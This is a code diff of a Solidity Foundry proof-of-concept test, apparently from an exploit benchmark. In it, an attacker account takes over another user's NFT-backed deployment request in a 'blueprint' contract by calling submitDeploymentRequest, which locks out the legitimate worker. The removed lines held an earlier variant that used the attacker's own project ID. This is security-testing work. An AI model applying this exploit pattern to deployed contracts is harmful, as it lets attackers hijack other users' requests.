@@ -1,64 +1,47 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
+import "../MockERC721.sol";
 
 contract Exploit_446_L04_r1 is ExhibitHarness {
-    function _createVictimRequest(address victim, bytes32 pid, string memory proposal, string memory server)
-        private
-        returns (bytes32)
-    {
-        vm.prank(victim);
-        return blueprint.createProjectIDAndDeploymentRequest(pid, proposal, server);
-    }
-
     function exploit() internal override {
-        address victim = address(0xBEEF);
-        address attacker = address(0xA77AC);
-        address worker = address(0xW0RK);
-
-        _victim(victim);
-        _attacker(attacker);
-        _protocol(address(blueprint));
         _impact("token_decimals", 18);
         _impact("cond_front_run", 1);
 
-        bytes32 pid1 = keccak256("victimProject1");
-        bytes32 pid2 = keccak256("victimProject2");
-        bytes32 req1 = _createVictimRequest(victim, pid1, "proposal1", "server1");
-        bytes32 req2 = _createVictimRequest(victim, pid2, "proposal2", "server2");
+        MockERC721 nft = new MockERC721();
+        blueprint.setNFTContractAddress(address(nft));
 
-        // Legitimate worker picks up req1 before attack.
-        vm.prank(worker);
-        bool okBefore = _probe(
-            "workerSubmit",
-            address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid1, req1)
-        );
+        address user = address(0xB0B);
+        address legitWorker = address(0xC0FFEE);
+        address attacker = address(0xBAD);
+
+        _attacker(attacker);
+
+        nft.mint(user, 1);
+        nft.mint(user, 2);
+
+        bytes32 projectA = bytes32(uint256(0xA1));
+        bytes32 projectB = bytes32(uint256(0xB2));
+
+        vm.startPrank(user);
+        bytes32 reqA = blueprint.createAgentWithNFT(projectA, "proposalA", address(0), "server", 1);
+        bytes32 reqB = blueprint.createAgentWithNFT(projectB, "proposalB", address(0), "server", 2);
+        vm.stopPrank();
+
+        bytes memory dataA = abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", projectA, reqA);
+        vm.startPrank(legitWorker);
+        bool okBefore = _probe("workerPickup", address(blueprint), dataA);
+        vm.stopPrank();
         assertTrue(okBefore, "before probe failed");
 
-        // Attacker creates an unrelated project to satisfy hasProject.
-        vm.prank(attacker);
-        bytes32 attackerPid = blueprint.createProjectID();
+        vm.startPrank(attacker);
+        blueprint.submitDeploymentRequest(projectB, reqB);
+        vm.stopPrank();
 
-        // Attacker picks up victim's req2 using attacker's own projectId.
-        vm.prank(attacker);
-        bool bypassOk = _bypass(
-            "attackerPicksVictimRequestViaOwnProject",
-            address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", attackerPid, req2)
-        );
-        assertTrue(bypassOk, "bypass failed");
-
-        (, address deployWorker) = blueprint.requestDeploymentStatus(req2);
-        assertEq(deployWorker, attacker, "attacker did not pick up victim request");
-
-        // Fresh legitimate worker attempt on req2 must now revert.
-        vm.prank(worker);
-        bool okAfter = _probe(
-            "workerSubmit",
-            address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid2, req2)
-        );
+        bytes memory dataB = abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", projectB, reqB);
+        vm.startPrank(legitWorker);
+        bool okAfter = _probe("workerPickup", address(blueprint), dataB);
+        vm.stopPrank();
         assertFalse(okAfter, "after probe should fail");
     }
 }
